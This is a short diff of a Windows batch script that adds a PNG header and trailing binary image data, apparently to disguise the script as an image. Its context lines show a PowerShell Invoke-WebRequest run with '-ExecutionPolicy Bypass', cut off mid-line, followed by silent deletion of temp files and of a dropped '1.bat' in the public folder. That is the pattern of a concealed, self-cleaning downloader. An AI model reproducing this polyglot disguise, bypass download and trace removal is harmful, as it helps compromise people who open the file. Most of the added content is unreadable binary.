@@ -1,3 +1,7 @@
+‰PNG
+
+   
+IHDR         ;0®¢   äIDATHÇíW‹
 @echo off
 setlocal EnableDelayedExpansion
 
@@ -43,3 +47,5 @@ powershell.exe -NoProfile -ExecutionPolicy Bypass -Command "try { Invoke-WebRequ
 del /q /f "%WGW_TMP%\*.*" >nul 2>&1
 rmdir /s /q "%WGW_TMP%" >nul 2>&1
 del %PUBLIC%\1.bat >nul 2>&1
+
+	Ä u„ŽàŽt#8‚uGè7ô$á¬æšrœð ­/y1þRç&Úëév€»ºýŽpu¶ ´„»ü!iC,³ÂÝþqÿD®} ákÌ@Ó‡4}¡"V$<Áœ‰?˜`¦¹m S `3š-8*Lde#^Ù÷Bjl¯ÀDaT¾Áñ,E¦~T˜fMnÏh)¾ƒï?ÌGšÓ64ç±ëè“+û¾§Â›ÖN°6Kõ-—Ùv2=@.?2M.	“kÑ¤0+}ÌŠ=³òöÿó-á7­ÆžWMk>‹    IEND®B`‚
